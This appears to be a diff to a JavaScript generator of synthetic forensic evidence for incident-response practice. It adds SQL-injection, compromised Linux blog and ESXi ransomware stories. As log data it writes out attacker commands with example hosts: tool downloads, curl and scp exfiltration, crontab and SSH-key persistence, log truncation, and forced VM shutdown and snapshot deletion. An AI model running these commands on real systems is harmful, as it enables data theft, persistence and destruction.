@@ -65,7 +65,7 @@ window.JEB_SAMPLE = (() => {
   const M = "m.madeup", X = "support", MACHINE = [1234567890, 1234567891, 1234567892], STAFF = "S-1-5-21-1111111111-2222222222-3333333333-", OWN = `S-1-5-21-${MACHINE.join("-")}-`;
   // Accounts only the later stories have: two that an intruder makes in the domain, and one a firewall signs in with.
   const DA = "backup_DA", EA = "backup_EA", L = "svc_ldap";
-  const SIDS = { [J]: STAFF + 1104, [S]: STAFF + 1105, [M]: STAFF + 1131, [A]: OWN + 500, [B]: OWN + 1001, [X]: OWN + 1002, SYSTEM: "S-1-5-18", [DA]: STAFF + 1201, [EA]: STAFF + 1202, [L]: STAFF + 1140 };
+  const SIDS = { [J]: STAFF + 1104, [S]: STAFF + 1105, [M]: STAFF + 1131, [A]: OWN + 500, [B]: OWN + 1001, [X]: OWN + 1002, SYSTEM: "S-1-5-18", [DA]: STAFF + 1201, [EA]: STAFF + 1202, [L]: STAFF + 1140, MSSQLSERVER: "S-1-5-80-1111111111-2222222222-3333333333-4444444444-1111111111" };
   const account = (who) => (SIDS[who] && SIDS[who].startsWith(STAFF) ? "EXAMPLE\\" : "FS01\\") + who;
   const home = (who) => "Users\\" + who, roam = (who) => home(who) + "\\AppData\\Roaming", local = (who) => home(who) + "\\AppData\\Local";
   const ran = (program, first, last = first) => add(PF, `${program.toUpperCase()}-${hex()}.pf`, between(4000, 60000), first, last);
@@ -218,6 +218,27 @@ window.JEB_SAMPLE = (() => {
   }
   // Harmless text, encoded the way PowerShell takes it: a person can decode it and read it.
   const ENCODED = btoa([..."Write-Output \"made up\""].map((c) => c + "\0").join(""));
+  // ---- a Linux server or an ESXi host: not the Windows drive, so a story of its own says everything there is.
+  // ``nix`` gives ``list``, the files on the machine as [path, bytes, changed, created, mode], and ``logs``, the records
+  // a collector brings back, as [path, bytes]. Both go to the page as UAC has them: a bodyfile and the files.
+  const dec = (day, time) => `2026-12-${two(day)} ${time}`;
+  const made = (kind) => ((window.TRAWL_MAKERS || {})[kind] ? window.TRAWL_MAKERS[kind]() : null);
+  const lines = (list) => new TextEncoder().encode(list.join("\n") + "\n");
+  function bodyfile(list) {
+    const out = [], seen = new Set();
+    let inode = 2000;
+    const row = (path, mode, bytes, changed, created, owner) => out.push(`0|${path}|${inode++}|${mode}|${owner}|${owner}|${Math.round(bytes)}|${seconds(changed)}|${seconds(changed)}|${seconds(changed)}|${seconds(created)}`);
+    for (const [path, bytes, changed, created = changed, mode = "-rw-r--r--"] of list) {
+      const parts = path.split("/").slice(1, -1);
+      for (let i = 1; i <= parts.length; i++) {
+        const up = "/" + parts.slice(0, i).join("/");
+        if (!seen.has(up)) { seen.add(up); row(up, "drwxr-xr-x", 4096, "2024-04-02 09:00:00", "2024-04-02 09:00:00", 0); }
+      }
+      row(path, mode, bytes, changed, created, /^\/(?:home|opt\/tomcat)\//.test(path) ? 997 : 0);
+    }
+    return out.join("\n") + "\n";
+  }
+
   const STORIES = [
     {
       id: "paste", title: "A pasted command (ClickFix)", days: "3 to 5 March",
@@ -1067,6 +1088,223 @@ window.JEB_SAMPLE = (() => {
         x.process(at(22, "03:20:00"), L, "C:\\ProgramData\\locker.exe", "locker.exe -p=\"C:\\Example Ltd\" -n=15", CMD);
       },
     },
+    {
+      id: "sqli", title: "A search box that talks to the database (SQL injection)", days: "13 to 14 March",
+      line: "Words typed into the staff web site's search reach SQL Server as orders, and the database is told to run programs. Modelled on public reports of SQL injection attacks in general.",
+      took: [13, 23, /\\(Customers|Finance)\\/],
+      steps: [
+        ["Fri 13 Mar, 22:40", "An address outside sends long, odd values to the site's search page, again and again. The server answers many with an error, then stops."],
+        ["23:02", "SQL Server's xp_cmdshell setting is switched on, and the database starts cmd.exe. It looks round: whoami, ipconfig, net."],
+        ["23:09", "certutil fetches a tool that gets the rights of the system, PrintSpoofer64.exe, into Users\\Public, and it is run."],
+        ["23:16", "A program, sqlassist.exe, is put in ProgramData\\SqlAssist with a scheduled task that starts it with the machine."],
+        ["23:25", "A second way in: a page, Help.aspx, is written into the web site and used for orders."],
+        ["23:34", "bcp and sqlcmd copy customer tables out of the database into Windows\\Temp."],
+        ["23:41", "7-Zip packs the copies, curl sends the archive out, and the archive and copies are deleted."],
+      ],
+      tell() {
+        const SQL = "Program Files\\Microsoft SQL Server\\MSSQL15.MSSQLSERVER\\MSSQL", TOOLS = "Program Files\\Microsoft SQL Server\\Client SDK\\ODBC\\170\\Tools\\Binn", KIT = PD + "\\SqlAssist";
+        server({ end: 15, web: [14, { 13: 22e6 }] });
+        add(SQL + "\\Binn", "sqlservr.exe", 5e5, "2024-02-02 16:00:00");
+        add(SQL + "\\Log", "ERRORLOG", 4e5, "2026-01-05 03:00:00", d(13, "23:41:00"));
+        for (const name of ["bcp.exe", "sqlcmd.exe"]) add(TOOLS, name, 2e5, "2024-02-02 16:00:00");
+        compiled(d(13, "23:25:20"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(13, "23:41:30")); ran("powershell.exe", "2023-01-01 10:00:00", d(13, "23:15:40"));
+        ["whoami.exe", "ipconfig.exe", "net.exe"].forEach((program, i) => ran(program, d(13, `23:0${3 + i}:1${i}`)));
+        ran("certutil.exe", d(13, "23:09:10"));
+        add(PUB, "PrintSpoofer64.exe", 28e3, d(13, "23:09:14")); ran("printspoofer64.exe", d(13, "23:11:02"));
+        add(KIT, "sqlassist.exe", 8e6, d(13, "23:16:05")); ran("sqlassist.exe", d(13, "23:17:10"), d(14, "06:00:00"));
+        add(TASKS, "SqlAssist Check", 3100, d(13, "23:18:00"));
+        add(PORTAL, "Help.aspx", 2100, d(13, "23:25:02"));
+        ran("bcp.exe", d(13, "23:34:05"), d(13, "23:36:10")); ran("sqlcmd.exe", d(13, "23:33:20"));
+        add(WTEMP, "customers.csv", 62e6, d(13, "23:34:40"), d(13, "23:35:10"), "", "gone", d(13, "23:44:00"));
+        add(WTEMP, "accounts.csv", 14e6, d(13, "23:36:15"), d(13, "23:36:30"), "", "gone", d(13, "23:44:05"));
+        add(WTEMP, "portal_data.7z", 21e6, d(13, "23:41:05"), d(13, "23:41:40"), "", "gone", d(13, "23:44:10"));
+        ran("7z.exe", d(13, "23:41:00")); ran("curl.exe", d(13, "23:42:00"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", temp = "C:\\Windows\\Temp\\", WHO = "MSSQLSERVER", CALL = "203.0.113.90";
+        const sql = "C:\\Program Files\\Microsoft SQL Server\\MSSQL15.MSSQLSERVER\\MSSQL\\Binn\\sqlservr.exe", tools = "C:\\Program Files\\Microsoft SQL Server\\Client SDK\\ODBC\\170\\Tools\\Binn\\", spoof = "C:\\Users\\Public\\PrintSpoofer64.exe", kit = "C:\\ProgramData\\SqlAssist\\sqlassist.exe";
+        x.actor = "SYSTEM";
+        x.sqlSetting(at(13, "23:02:10"), "xp_cmdshell", 0, 1);
+        [["23:03:10", "whoami.exe", "whoami"], ["23:04:11", "ipconfig.exe", "ipconfig /all"], ["23:05:12", "net.exe", "net group \"Domain Admins\" /domain"]].forEach(([time, name, words]) => {
+          x.process(at(13, time), WHO, CMD, `cmd.exe /c ${words}`, sql);
+          x.process(at(13, time) + 1, WHO, sys + name, words, CMD);
+        });
+        x.process(at(13, "23:09:10"), WHO, CMD, "cmd.exe /c certutil -urlcache -f https://files.example.net/tools/ps.txt " + spoof, sql);
+        x.process(at(13, "23:09:11"), WHO, sys + "certutil.exe", `certutil -urlcache -f https://files.example.net/tools/ps.txt ${spoof}`, CMD);
+        x.process(at(13, "23:11:02"), WHO, spoof, "PrintSpoofer64.exe -i -c cmd", CMD);
+        x.shell(at(13, "23:15:40"), "SYSTEM", `Invoke-WebRequest https://files.example.net/sqlassist.exe -OutFile ${kit}`);
+        x.task("SqlAssist Check", { who: "SYSTEM", command: kit, args: "connect tunnel.example.net:443", trigger: "startup" });
+        x.process(at(13, "23:17:10"), "SYSTEM", kit, "sqlassist.exe connect tunnel.example.net:443", sys + "svchost.exe");
+        x.process(at(13, "23:33:20"), WHO, tools + "sqlcmd.exe", "sqlcmd -E -Q \"SELECT name FROM sys.databases\"", CMD);
+        x.process(at(13, "23:34:05"), WHO, tools + "bcp.exe", `bcp Portal.dbo.Customers out ${temp}customers.csv -c -T`, CMD);
+        x.process(at(13, "23:36:10"), WHO, tools + "bcp.exe", `bcp Portal.dbo.Accounts out ${temp}accounts.csv -c -T`, CMD);
+        x.process(at(13, "23:41:00"), "SYSTEM", "C:\\Program Files\\7-Zip\\7z.exe", `7z.exe a ${temp}portal_data.7z ${temp}customers.csv ${temp}accounts.csv`, CMD);
+        x.process(at(13, "23:42:00"), "SYSTEM", sys + "curl.exe", `curl.exe -T ${temp}portal_data.7z https://files.example.net/in/`, CMD);
+        x.sent(sys + "curl.exe", "SYSTEM", at(13, "23:42:00"), at(13, "23:43:30"), 22e6, 2e5);
+        x.sent(kit, "SYSTEM", at(13, "23:17:10"), at(14, "06:00:00"), 3e6, 1e6);
+        // The web site's own log. The odd values are only letters and signs: they would do nothing anywhere.
+        const from = "198.51.100.144", search = "/Portal/Search.aspx", page = "/Portal/Help.aspx", odd = { ip: from, page: search };
+        x.served(12, [], 3000);
+        x.served(13, [{ ...odd, t: "22:40:10", query: "q=%27%27%27%27%27%27%27%27", status: 500, times: 12, every: 9 }, { ...odd, t: "22:44:02", query: "q=%27+information_schema+%27%27%27", status: 500, times: 8, every: 13 },
+          { ...odd, t: "22:49:30", query: "q=%27%27+UNI+SEL+%27%27%27%27%27", status: 500, times: 15, every: 7 }, { ...odd, t: "22:56:40", query: "q=%27%27+%40%40version+%27%27", status: 200, times: 4, every: 20 },
+          { ip: from, ua: "python-requests/2.31.0", t: "23:25:40", page }, { ip: from, ua: "python-requests/2.31.0", t: "23:26:10", method: "POST", page, times: 34, every: 25 }], 3000);
+        x.served(14, [], 3000);
+      },
+    },
+    // The next two are not the Windows drive: each has ``nix`` in place of ``tell`` and ``left``.
+    {
+      id: "roller", title: "A blog that runs commands (Apache Roller)", days: "14 to 15 December", linux: true,
+      line: "A flaw in a Linux blog server lets one request run commands. Then come a miner, a password used again and a new administrator. Modelled on reports of attacks on Apache Roller (CVE-2026-129448), November 2026.",
+      steps: [
+        ["Mon 14 Dec, 03:05", "An address outside reads the blog, then sends data to its XML-RPC page, roller-services/xmlrpc, where the flaw is. The server answers 500, then 200. The log keeps no more than that."],
+        ["03:09", "The blog's own account, tomcat, runs commands: id, uname and a look at the password file. It reads the blog's settings, which hold a database password."],
+        ["03:20", "A program is fetched into a hidden folder, /tmp/.x, made able to run and started: it mines cryptocurrency. A line is put in tomcat's crontab so that it comes back."],
+        ["Tue 15 Dec, 02:10", "The same address signs in over SSH as m.madeup, the administrator, with a password. It is not the machine's usual address for m.madeup."],
+        ["02:14", "With sudo, an account named support is made and put in the sudo group, and a key is added to root's authorized_keys."],
+        ["02:22", "m.madeup's account goes on to the database server, 10.0.0.20, over SSH and copies the blog's database off."],
+        ["02:41", "The history is switched off, and the sign-in records in wtmp and syslog are emptied."],
+      ],
+      nix() {
+        const BLOG = "/opt/tomcat/webapps/roller", weblog = made("weblog"), linux = made("linux"), list = [], logs = [];
+        const file = (path, bytes, changed, created = changed, mode) => list.push([path, bytes, changed, created, mode]);
+        // An ordinary small web server, set up in April 2024.
+        const old = "2024-04-02 09:14:00";
+        for (const name of ["passwd", "group", "shadow", "sudoers", "crontab", "hosts", "hostname", "fstab", "ssh/sshd_config", "nginx/nginx.conf", "nginx/sites-enabled/blog", "systemd/system/tomcat.service", "logrotate.d/tomcat", "cron.d/certbot", "cron.daily/blog-backup"])
+          file("/etc/" + name, between(200, 6000), name === "shadow" || name === "passwd" || name === "group" ? dec(15, "02:14:40") : old, old, name === "shadow" ? "-rw-r-----" : undefined);
+        for (const name of ["bash", "cat", "curl", "ssh", "sudo", "tar", "find", "chmod", "useradd", "truncate", "mysqldump", "scp", "gzip", "id", "uname"]) file("/usr/bin/" + name, between(3e4, 2e6), old, old, "-rwxr-xr-x");
+        for (const name of ["bootstrap.jar", "tomcat-juli.jar", "commons-daemon.jar"]) file("/opt/tomcat/bin/" + name, between(2000, 3e4), old, old, "-rwxr-x---");
+        for (const name of ["server.xml", "web.xml", "context.xml", "tomcat-users.xml"]) file("/opt/tomcat/conf/" + name, between(2000, 9000), old);
+        file(BLOG + "/WEB-INF/classes/roller-custom.properties", 1900, "2025-06-10 11:00:00", old);
+        for (let i = 0; i < 40; i++) file(`${BLOG}/WEB-INF/lib/module${between(10, 99)}-${i}.jar`, between(2e4, 4e6), old);
+        for (let i = 0; i < 120; i++) { const when = `2025-${two(between(1, 12))}-${between(10, 28)} ${clock(between(9, 17))}`; file(`/opt/tomcat/uploads/blog/photo_${between(1000, 9999)}_${i}.jpg`, between(2e4, 3e6), when); }
+        for (let day = 1; day <= 15; day++) file(`/var/backups/blog/blog-2026-12-${two(day)}.sql.gz`, between(4e6, 9e6), dec(day, "02:00:40"));
+        file("/var/lib/roller/search-index/segments_2", 4e4, dec(15, "01:00:00"), old);
+        file("/home/m.madeup/.ssh/authorized_keys", 200, old, old, "-rw-------");
+        file("/home/m.madeup/.ssh/known_hosts", 900, dec(15, "02:22:10"), old);
+        file("/home/m.madeup/.bash_history", 2200, dec(15, "02:41:00"), old, "-rw-------");
+        file("/root/.ssh/authorized_keys", 400, dec(15, "02:15:05"), old, "-rw-------");
+        for (const [name, when] of [["auth.log", dec(15, "03:00:00")], ["audit/audit.log", dec(15, "03:00:00")], ["syslog", dec(15, "02:41:20")], ["wtmp", dec(15, "02:41:20")], ["nginx/error.log", dec(15, "03:00:00")]]) file("/var/log/" + name, name === "syslog" || name === "wtmp" ? 0 : between(1e3, 2e6), when, old, "-rw-r-----"); // emptied
+        // What the intruder left.
+        file("/tmp/.x/kworker", 4.2e6, dec(14, "03:20:12"), dec(14, "03:20:12"), "-rwxr-xr-x");
+        file("/tmp/.x/config.json", 800, dec(14, "03:20:30"));
+        file("/var/spool/cron/crontabs/tomcat", 90, dec(14, "03:22:00"), dec(14, "03:22:00"), "-rw-------");
+        file("/home/support/.bash_logout", 220, dec(15, "02:14:31"));
+        // The blog's visitors. No random numbers are shared with the Windows stories.
+        const pages = ["/roller/main/", "/roller/main/entry/spring_opening", "/roller/main/entry/a_new_kiln", "/roller/main/entry/market_dates", "/roller/main/category/News", "/roller/main/feed/entries/atom", "/roller/theme/style.css", "/roller/theme/logo.png", "/favicon.ico"];
+        const EVIL = "203.0.113.44";
+        for (const day of [13, 14, 15]) {
+          const requests = [];
+          for (let i = 0; i < 180; i++) requests.push({ t: clock(between(7, 22)), ip: `192.0.2.${between(100, 160)}`, page: pages[between(0, pages.length - 1)] });
+          for (let i = 0; i < 4; i++) requests.push({ t: `0${i + 1}:1${i}:00`, ip: "192.0.2.10", page: "/robots.txt", status: 404, ua: "Mozilla/5.0 (compatible; ExampleBot/1.0; +http://www.example.com/bot)" });
+          // Any web server is asked for pages it does not have, all day.
+          for (const [i, page] of ["/wp-login.php", "/.env", "/phpmyadmin/", "/admin/config.php", "/.git/config"].entries()) requests.push({ t: `11:2${i}:0${i}`, ip: "198.51.100.23", page, status: 404, times: 8, every: 2 });
+          requests.push({ t: "09:05:00", ip: "10.0.0.5", page: "/roller/roller-ui/login.rol" }, { t: "09:05:09", ip: "10.0.0.5", method: "POST", page: "/roller/roller_j_security_check", status: 302 });
+          if (day === 14) requests.push({ t: "03:05:02", ip: EVIL, page: "/roller/main/" }, { t: "03:05:30", ip: EVIL, page: "/roller/roller-ui/login.rol" }, { t: "03:07:12", ip: EVIL, method: "POST", page: "/roller/roller-services/xmlrpc", status: 500, times: 3, every: 11 },
+            { t: "03:08:05", ip: EVIL, method: "POST", page: "/roller/roller-services/xmlrpc", times: 9, every: 70 });
+          if (weblog) logs.push([`var/log/tomcat10/localhost_access_log.${dec(day, "").trim()}.txt`, weblog.apache({ day: dec(day, "").trim(), quiet: 0, requests: requests.sort((a, b) => (a.t < b.t ? -1 : 1)) })]);
+          file(`/var/log/tomcat10/localhost_access_log.${dec(day, "").trim()}.txt`, between(3e4, 9e4), dec(day, "23:59:50"), dec(day, "00:00:02"));
+        }
+        if (linux) {
+          const t = (day, time) => seconds(dec(day, time)), auth = [], say = (day, time, text) => auth.push({ t: t(day, time), say: text });
+          // Ordinary: the administrator from inside with a key, updates, and the nightly jobs. The internet guesses at passwords.
+          for (const day of [10, 11, 12, 13]) {
+            auth.push({ t: t(day, "09:02:00"), in: "m.madeup", ip: "10.0.0.5", key: true }, { t: t(day, "09:04:00"), sudo: "/usr/bin/apt update", who: "m.madeup" }, { t: t(day, "09:06:00"), sudo: "/usr/bin/systemctl restart tomcat", who: "m.madeup" });
+            say(day, "02:00:01", "CRON[811]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)");
+            auth.push({ t: t(day, "04:30:00"), wrong: "root", ip: "198.51.100.23", times: 20, every: 4 }, { t: t(day, "04:32:00"), wrong: "admin", ip: "198.51.100.23", times: 15, every: 5, unknown: true });
+          }
+          auth.push({ t: t(15, "02:10:11"), in: "m.madeup", ip: EVIL },
+            { t: t(15, "02:14:02"), sudo: "/usr/sbin/useradd -m -s /bin/bash support", who: "m.madeup" }, { t: t(15, "02:14:03"), made: "support" },
+            { t: t(15, "02:14:40"), sudo: "/usr/sbin/usermod -aG sudo support", who: "m.madeup" }, { t: t(15, "02:14:41"), group: "sudo", who: "support" },
+            { t: t(15, "02:15:05"), sudo: "/usr/bin/tee -a /root/.ssh/authorized_keys", who: "m.madeup" },
+            { t: t(15, "02:41:20"), sudo: "/usr/bin/truncate -s 0 /var/log/wtmp /var/log/syslog", who: "m.madeup" });
+          logs.push(["var/log/auth.log", linux.auth({ host: "blog01", style: "new", entries: auth })]);
+          const cmd = (day, time, run, more = {}) => ({ t: t(day, time), run, uid: 997, who: "tomcat", dir: "/opt/tomcat", ...more });
+          const audit = [];
+          for (const day of [10, 11, 12, 13, 14, 15]) audit.push(cmd(day, "02:00:05", ["mysqldump", "--single-transaction", "-h", "10.0.0.20", "-u", "roller", "roller"], { uid: 0, who: "root", dir: "/root" }), cmd(day, "02:00:30", ["gzip", "-9"], { uid: 0, who: "root", dir: "/root" }));
+          audit.push(cmd(14, "03:09:04", ["sh", "-c", "id"]), cmd(14, "03:09:20", ["uname", "-a"]), cmd(14, "03:09:41", ["cat", "/etc/passwd"]),
+            cmd(14, "03:11:02", ["cat", "/opt/tomcat/webapps/roller/WEB-INF/classes/roller-custom.properties"]),
+            cmd(14, "03:20:08", ["curl", "-s", "-o", "/tmp/.x/kworker", "http://198.51.100.61/kw"]), cmd(14, "03:20:12", ["chmod", "+x", "/tmp/.x/kworker"]),
+            cmd(14, "03:20:31", ["/tmp/.x/kworker", "-o", "stratum+tcp://pool.example.net:3333"], { exe: "/tmp/.x/kworker" }),
+            cmd(14, "03:22:00", ["sh", "-c", "echo '*/15 * * * * /tmp/.x/kworker' | crontab -"]));
+          logs.push(["var/log/audit/audit.log", linux.audit({ entries: audit })]);
+          // The administrator's history, with times: ordinary work, then what somebody with their password typed.
+          const typed = (day, time, text) => ({ t: t(day, time), text });
+          logs.push(["home/m.madeup/.bash_history", linux.history({ commands: [
+            typed(10, "09:03:00", "sudo apt update"), typed(10, "09:05:00", "sudo systemctl restart tomcat"), typed(11, "09:10:00", "df -h"), typed(12, "09:08:00", "tail -n 50 /var/log/nginx/error.log"), typed(13, "09:12:00", "ls -l /var/backups/blog"),
+            typed(15, "02:10:40", "id"), typed(15, "02:11:02", "sudo -l"), typed(15, "02:12:30", "cat /opt/tomcat/webapps/roller/WEB-INF/classes/roller-custom.properties"),
+            typed(15, "02:22:10", "ssh m.madeup@10.0.0.20"), typed(15, "02:31:00", "scp m.madeup@10.0.0.20:/var/backups/roller.sql.gz drop@203.0.113.60:in/"), typed(15, "02:40:55", "unset HISTFILE")] })]);
+          logs.push(["root/.ssh/authorized_keys", lines(["ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAImadeupkeyformadeuptest backup@example.net", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAImadeupkeythatwasaddedlater support@example.net"])]);
+        }
+        return { list, logs };
+      },
+    },
+    {
+      id: "esxi", title: "The host under the servers (ESXi)", days: "18 March", linux: true,
+      line: "Somebody with the root password of the host that runs the other servers switches them off and locks their disks. Modelled on public reports of ransomware against VMware ESXi in general.",
+      steps: [
+        ["Wed 18 Mar, 01:38", "root signs in to the host's web page from 10.0.0.31, a workstation inside, and SSH is switched on."],
+        ["01:44", "root signs in over SSH from the same address."],
+        ["01:50", "The virtual machines are listed."],
+        ["02:00", "The host is told to run programs nobody has signed for, and every running machine is switched off by force."],
+        ["02:05", "The machines' snapshots are removed."],
+        ["02:10", "A program, /tmp/enc, is run over the datastore. The machines' disks end .locked, with a note beside them."],
+        ["02:30", "The host's vmkernel log is deleted."],
+      ],
+      nix() {
+        const linux = made("linux"), list = [], logs = [], STORE = "/vmfs/volumes/datastore1", file = (path, bytes, changed, created = changed, mode) => list.push([path, bytes, changed, created, mode]);
+        const old = "2025-02-11 10:00:00";
+        for (const name of ["passwd", "shadow", "hosts", "resolv.conf", "vmware/hostd/config.xml", "vmware/esx.conf", "ssh/sshd_config"]) file("/etc/" + name, between(200, 4e4), old);
+        for (const name of ["esxcli", "vim-cmd", "vmkfstools", "sh", "chmod", "rm"]) file("/bin/" + name, between(3e4, 2e6), old, old, "-rwxr-xr-x");
+        for (const vm of ["dc01", "fileserver", "sql01", "web01"]) {
+          const at_ = `${STORE}/${vm}/${vm}`;
+          file(at_ + ".vmx", 3000, "2026-03-18 02:00:30", old);
+          for (const [ending, size] of [[".vmdk", 600], ["-flat.vmdk", between(4e10, 2e11)], [".nvram", 8000]]) file(at_ + ending + ".locked", size, "2026-03-18 02:1" + between(0, 4) + ":0" + between(0, 9), old);
+          file(`${STORE}/${vm}/HOW_TO_RECOVER.txt`, 1800, "2026-03-18 02:14:50");
+          file(`${STORE}/${vm}/vmware.log`, 4e5, "2026-03-18 02:00:20", old);
+        }
+        file("/tmp/enc", 7e5, "2026-03-18 02:09:40", "2026-03-18 02:09:40", "-rwxr-xr-x");
+        for (const name of ["auth.log", "shell.log", "hostd.log", "vobd.log"]) file("/var/run/log/" + name, between(3e4, 2e6), "2026-03-18 03:00:00", old);
+        if (linux) {
+          const t = (day, time) => seconds(d(day, time)), iso = (day, time) => d(day, time).replace(" ", "T") + ".000Z";
+          const hostd = (day, time, n, text) => `${iso(day, time)} info hostd[2099000] [Originator@6876 sub=Vimsvc.ha-eventmgr opID=${n}] Event ${n} : ${text}`;
+          logs.push(["var/run/log/auth.log", linux.auth({ style: "esxi", entries: [{ t: t(11, "09:30:00"), in: "root", ip: "10.0.0.15" }, { t: t(18, "01:44:10"), in: "root", ip: "10.0.0.31" }] })]);
+          // Ordinary: vCenter and the administrator, the week before. Then what was done with the root password.
+          logs.push(["var/run/log/hostd.log", lines([hostd(11, "09:28:00", 90, "User root@10.0.0.15 logged in as Mozilla/5.0"), hostd(17, "23:00:00", 95, "User vpxuser@10.0.0.2 logged in as VMware-client/8.0"), hostd(18, "01:38:12", 101, "User root@10.0.0.31 logged in as Mozilla/5.0")])]);
+          logs.push(["var/run/log/vobd.log", lines([`${iso(18, "01:40:05")}: [UserLevelCorrelator] 100us: [esx.audit.ssh.enabled] SSH access has been enabled.`])]);
+          const typed = (day, time, text) => ({ t: t(day, time), text });
+          logs.push(["var/run/log/shell.log", linux.shell({ entries: [typed(11, "09:31:00", "esxcli system version get"), typed(11, "09:32:10", "df -h"), typed(18, "01:50:02", "esxcli vm process list"), typed(18, "01:50:20", "vim-cmd vmsvc/getallvms"),
+            typed(18, "02:00:05", "esxcli system settings kernel set -s execInstalledOnly -v FALSE"), ...[2101, 2102, 2103, 2104].map((n, i) => typed(18, `02:00:${two(20 + i * 3)}`, "esxcli vm process kill --type=force --world-id=" + n)),
+            ...[1, 2, 3, 4].map((n, i) => typed(18, `02:05:${two(10 + i * 4)}`, "vim-cmd vmsvc/snapshot.removeall " + n)), typed(18, "02:09:45", "chmod +x /tmp/enc"), typed(18, "02:10:00", `/tmp/enc ${STORE}`), typed(18, "02:30:00", "rm -f /var/log/vmkernel.log")] })]);
+        }
+        return { list, logs };
+      },
+    },
+    // An ordinary machine on which nothing happened, to try the findings and an AI review on. It is not in the list
+    // of break-ins the start page shows.
+    {
+      id: "quiet", title: "An ordinary week (nothing happened)", days: "12 March", hidden: true,
+      line: "The server with its usual week: people at work, updates, the nightly backup, the IT supplier on TeamViewer and an administrator at PowerShell.",
+      took: [12, 10, /^$/],
+      steps: [],
+      tell() {
+        server({ end: 13, typed: d(12, "10:20:00"), web: [12, {}], support: [d(12, "14:40:00"), d(12, "14:41:00"), d(12, "14:00:00")] });
+        ran("powershell.exe", "2023-01-01 10:00:00", d(12, "10:20:00")); ran("mmc.exe", d(12, "10:12:00"));
+        add("Program Files\\Example Monitoring", "monitor-agent.exe", 6e6, d(4, "14:05:00"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\";
+        x.actor = A;
+        x.msi(at(4, "14:05:00"), A, "Example Monitoring Agent", "3.2.0", "Example Software Ltd");
+        x.signIn(at(12, "10:05:12"), A, 10, "10.0.0.15"); x.session(A, at(12, "10:05:14"), at(12, "10:31:00"), "10.0.0.15");
+        x.history(A, ["Get-Service", "Get-EventLog -LogName System -Newest 20", "Get-SmbShare", "ipconfig /all", "Get-HotFix | Sort-Object InstalledOn", "Restart-Service -Name Spooler"]);
+        x.shell(at(12, "10:12:30"), A, "Get-HotFix | Sort-Object InstalledOn");
+        x.shell(at(12, "10:20:00"), A, "Restart-Service -Name Spooler");
+        x.process(at(12, "10:12:00"), A, sys + "mmc.exe", "mmc.exe services.msc", DESKTOP);
+        x.viewer.push({ id: "1002003004", name: "EXAMPLE-IT-SUPPORT", t: at(12, "14:00:00"), end: at(12, "14:40:00"), account: A, sort: "RemoteControl" });
+        for (let day = 9; day <= 12; day++) x.served(day, [], 3000);
+      },
+    },
   ];
 
   const HEADER = "EntryNumber,SequenceNumber,InUse,ParentEntryNumber,ParentSequenceNumber,ParentPath,FileName,Extension,FileSize,IsDirectory,IsAds,Created0x10,Created0x30,LastModified0x10,LastRecordChange0x10,LastAccess0x10";
@@ -1076,6 +1314,10 @@ window.JEB_SAMPLE = (() => {
   function listing(id, kept) {
     const at = STORIES.findIndex((s) => s.id === id), chosen = STORIES[at] || STORIES.find((s) => s.id === "full");
     seed = 4242 + STORIES.indexOf(chosen);  // each one is the same every time
+    if (chosen.linux) { // no Windows drive: the list is a bodyfile, and the records come beside it
+      const got = chosen.nix(), text = bodyfile(got.list);
+      return { name: `Made-up break-in, ${chosen.title}.txt`, text: () => text, logs: got.logs };
+    }
     story = []; from = new Map(); moved = new Map();
     chosen.tell();
     let n = 0, entry = 100;
@@ -1110,7 +1352,7 @@ window.JEB_SAMPLE = (() => {
   }
   function file(id) {
     const { name, text } = listing(id, null);
-    return new File([text()], name, { type: "text/csv" });
+    return new File([text()], name, { type: name.endsWith(".txt") ? "text/plain" : "text/csv" });
   }
 
   // ---- a made-up collection: the listing, with the change journal, Prefetch files, Recycle Bin records,
@@ -1175,7 +1417,7 @@ window.JEB_SAMPLE = (() => {
     const guid = () => `${hex()}-${hex(4)}-${hex(4)}-${hex(4)}-${hex(12)}`.toLowerCase();
     // "portal" is the account the staff web site runs as.
     const sidOf = (who) => (who === "portal" ? "S-1-5-82-1111111111-2222222222-3333333333-1111111111-2222222222" : SIDS[who]);
-    const domainOf = (who) => (who === "SYSTEM" ? "NT AUTHORITY" : who === "portal" ? "IIS APPPOOL" : account(who).split("\\")[0]);
+    const domainOf = (who) => (who === "SYSTEM" ? "NT AUTHORITY" : who === "MSSQLSERVER" ? "NT SERVICE" : who === "portal" ? "IIS APPPOOL" : account(who).split("\\")[0]);
     const by = (who) => ({ SubjectUserSid: sid(sidOf(who)), SubjectUserName: who, SubjectDomainName: domainOf(who), SubjectLogonId: hex64(who === "SYSTEM" ? 0x3e7 : 0x8dcdc) });
     const windows = { SubjectUserSid: sid(SIDS.SYSTEM), SubjectUserName: "FS01$", SubjectDomainName: "EXAMPLE", SubjectLogonId: hex64(0x3e7) };
     const audit = (id, t, data) => event("Security", { id, t, provider: AUDIT, level: 0, data });
@@ -1254,6 +1496,8 @@ window.JEB_SAMPLE = (() => {
         event(GUARD + "/Operational", { id: 5007, t, provider: GUARD, level: 4, sid: SIDS.SYSTEM, data: { "Product Name": "Microsoft Defender Antivirus", "Old Value": "", "New Value": `HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\${path} = 0x0` } });
         software["Microsoft\\Windows Defender\\Exclusions\\Paths"] = { t, values: { [path]: 0 } };
       },
+      // SQL Server saying in the Application log that one of its settings was changed.
+      sqlSetting: (t, name, was, now) => event("Application", { id: 15457, t, provider: "MSSQLSERVER", level: 4, data: [name, String(was), String(now), "Run the RECONFIGURE statement to install."] }),
       // ---- openings and covers. No random numbers in these either.
       command: (t, who, path, command, parent) => audit(4688, t, { ...by(who), NewProcessId: hex64(4400 + t % 400 * 4), NewProcessName: path, TokenElevationType: "%%1936", ProcessId: hex64(4396), CommandLine: command,
         TargetUserSid: sid("S-1-0-0"), TargetUserName: "-", TargetDomainName: "-", TargetLogonId: hex64(0), ParentProcessName: parent }),
@@ -1515,7 +1759,10 @@ window.JEB_SAMPLE = (() => {
   }
 
   function collection(id) {
-    const kept = { rows: [], lost: 0 }, { name, text } = listing(id, kept), { dir, chosen } = kept;
+    const kept = { rows: [], lost: 0 }, { name, text, logs: nixLogs } = listing(id, kept), { dir, chosen } = kept;
+    // UAC gives the bodyfile under bodyfile/, and each log at the path it had.
